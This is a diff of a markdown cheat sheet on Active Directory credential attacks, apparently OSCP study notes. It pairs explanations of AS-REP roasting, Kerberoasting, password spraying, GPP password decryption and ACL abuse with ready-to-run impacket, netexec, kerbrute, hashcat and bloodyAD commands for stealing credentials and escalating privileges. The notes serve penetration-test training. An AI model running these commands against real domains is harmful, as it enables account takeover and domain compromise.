@@ -2,72 +2,74 @@
 
 [← Back to index](../README.md)
 
-> These turn a low-priv domain user into more credentials. Crack offline with hashcat (banned-tool-free). Always try **password reuse / spraying** first — it's the most common OSCP path.
+These attacks turn a low-privilege domain user into *more* credentials. Each one abuses a specific, legitimate AD feature — understanding *which* feature is what lets you recognise the opportunity in your BloodHound/LDAP output. Crack everything offline (no banned tools), and remember: **try password reuse/spraying first** — it's the most common OSCP AD win, and it needs no exotic technique.
 
-## AS-REP Roasting (no creds needed if you have a user list)
+## AS-REP Roasting — abuses "no Kerberos pre-auth"
 
-Users with **"Do not require Kerberos preauth"** leak a crackable hash with no auth.
+**The feature:** normally Kerberos makes you prove your password *before* it sends anything crackable. Accounts flagged **"Do not require Kerberos pre-authentication"** skip that — so the DC will hand you an encrypted blob (derived from the user's password) with **no authentication at all**. You crack it offline.
 ```bash
+# no creds — just a user list:
 impacket-GetNPUsers $DOMAIN/ -usersfile users.txt -no-pass -dc-ip $DC_IP -format hashcat
-# with a valid cred, find them automatically:
+# with a cred, find them automatically:
 impacket-GetNPUsers $DOMAIN/$USER:$PASS -request -dc-ip $DC_IP -format hashcat -outputfile asrep.txt
 hashcat -m 18200 asrep.txt rockyou.txt
 ```
+**Why it's a quick win:** it works pre-auth, so a single enumerated username with this flag set is a free crack attempt. BloodHound marks these users; always check.
 
-## Kerberoasting (needs any valid domain cred)
+## Kerberoasting — abuses service account SPNs
 
-Service accounts with an **SPN** → request a TGS, crack it offline.
+**The feature:** any domain user can request a service ticket (TGS) for any service account that has a **Service Principal Name (SPN)**. That ticket is encrypted with the *service account's password hash* — so you request it and crack it offline. Service accounts are often human-set passwords that never expire *and* are over-privileged, so a cracked one frequently lands you high.
 ```bash
 impacket-GetUserSPNs $DOMAIN/$USER:$PASS -dc-ip $DC_IP -request -outputfile tgs.txt
-netexec ldap $DC -u $USER -p $PASS --kerberoasting kerb.txt
 hashcat -m 13100 tgs.txt rockyou.txt
 ```
-Service accounts are often over-privileged — a cracked SPN frequently lands you a local admin or Domain Admin.
+**Why it matters:** needs only *any* valid domain credential. The crack rate is high because service passwords are often weak and ancient — and the reward is often a local-admin or DA-equivalent account.
 
-## Password spraying (post-enum)
+## Password spraying — abuses password reuse + weak policies
 
+**The idea:** people pick `Season+Year!`. You spray one such guess across *all* users (not many guesses at one user — that locks accounts).
 ```bash
-netexec smb $DC -u users.txt -p 'Welcome2026!' --continue-on-success    # one pass, many users
-kerbrute passwordspray -d $DOMAIN --dc $DC users.txt 'Season2026!'
+netexec smb $DC -u users.txt -p 'Autumn2026!' --continue-on-success
+kerbrute passwordspray -d $DOMAIN --dc $DC users.txt 'Welcome1'
 ```
-> Check lockout policy first (`--pass-pol`). Spray 1 password per round, wait out the observation window.
+> **Lockout discipline:** check `--pass-pol` first; spray **one** password per observation window. Locking out the domain mid-exam is a self-inflicted failure.
 
-## Credentials in SYSVOL (GPP)
+## GPP passwords — abuses a Microsoft design flaw
 
+**The feature/flaw:** old Group Policy Preferences stored passwords in `SYSVOL` (readable by all domain users) encrypted with a key Microsoft *published*. So any user can decrypt them.
 ```bash
-netexec smb $DC -u $USER -p $PASS -M gpp_password        # decrypts cpassword from Groups.xml
+netexec smb $DC -u $USER -p $PASS -M gpp_password     # auto-finds + decrypts Groups.xml cpassword
 ```
 
-## ACL / object-control abuse (from BloodHound edges)
+## ACL / object-control abuse — abuses delegated permissions
 
+**The feature:** admins delegate rights (reset this group's passwords, manage that OU). Misconfigured, these become privilege escalation. BloodHound shows them as **edges** out of your user:
 ```bash
-# GenericAll / GenericWrite on a USER -> set a fake SPN (targeted Kerberoast) or reset their password
+# ForceChangePassword / GenericAll on a USER -> reset their password:
 net rpc password "victim" "NewPass123!" -U "$DOMAIN"/"$USER"%"$PASS" -S $DC
-# ForceChangePassword:
-impacket-changepasswd $DOMAIN/victim@$DC -newpass 'NewPass123!' -altuser $USER -altpass $PASS
-# GenericAll on a GROUP -> add yourself:
+# GenericAll / AddMember on a GROUP -> add yourself:
 bloodyAD -u $USER -p $PASS -d $DOMAIN --host $DC add groupMember "Target Group" $USER
-# WriteDACL on the domain -> grant yourself DCSync (see lateral-movement)
-# Targeted Kerberoast (GenericWrite -> add SPN -> roast -> remove):
+# GenericWrite on a user -> targeted Kerberoast (add an SPN, roast, remove):
 targetedKerberoast.py -d $DOMAIN -u $USER -p $PASS
+# WriteDACL on the domain object -> grant yourself DCSync rights (see lateral-movement)
 ```
+**How to recognise it:** you don't guess these — BloodHound *tells* you ("user X has GenericAll on group Y"). The attack is just *exercising the permission AD already granted*.
 
-## Decision flow
+## Putting it together
 
 ```mermaid
 flowchart TD
-  A["low-priv domain user"] --> B{"BloodHound / enum shows..."}
-  B -->|AS-REP roastable user| C["GetNPUsers -> hashcat 18200"]
-  B -->|SPN account| D["GetUserSPNs -> hashcat 13100"]
-  B -->|lockout headroom| E["spray a common password"]
+  A["low-priv domain user"] --> B{"BloodHound / LDAP shows..."}
+  B -->|no-preauth user| C["AS-REP roast -> hashcat 18200"]
+  B -->|SPN account| D["Kerberoast -> hashcat 13100"]
+  B -->|lockout headroom| E["spray a seasonal password"]
   B -->|GPP in SYSVOL| F["gpp_password -> plaintext"]
-  B -->|ACL edge| G["reset pw / add to group / DCSync rights"]
-  C --> H["new credentials"]
+  B -->|ACL edge| G["reset pw / add to group / grant DCSync"]
+  C --> H["NEW credentials"]
   D --> H
   E --> H
   F --> H
   G --> H
-  H --> I["validate everywhere -> lateral movement"]
+  H --> I["validate everywhere + re-run BloodHound as this user"]
 ```
-
-Every new credential → re-validate against **every** host and re-run BloodHound as that user. Keep climbing until you reach a local admin on a host or Domain Admin.
+Every new credential → re-validate against every host and re-map from that user. You're climbing a ladder of trust relationships; each rung reveals the next.
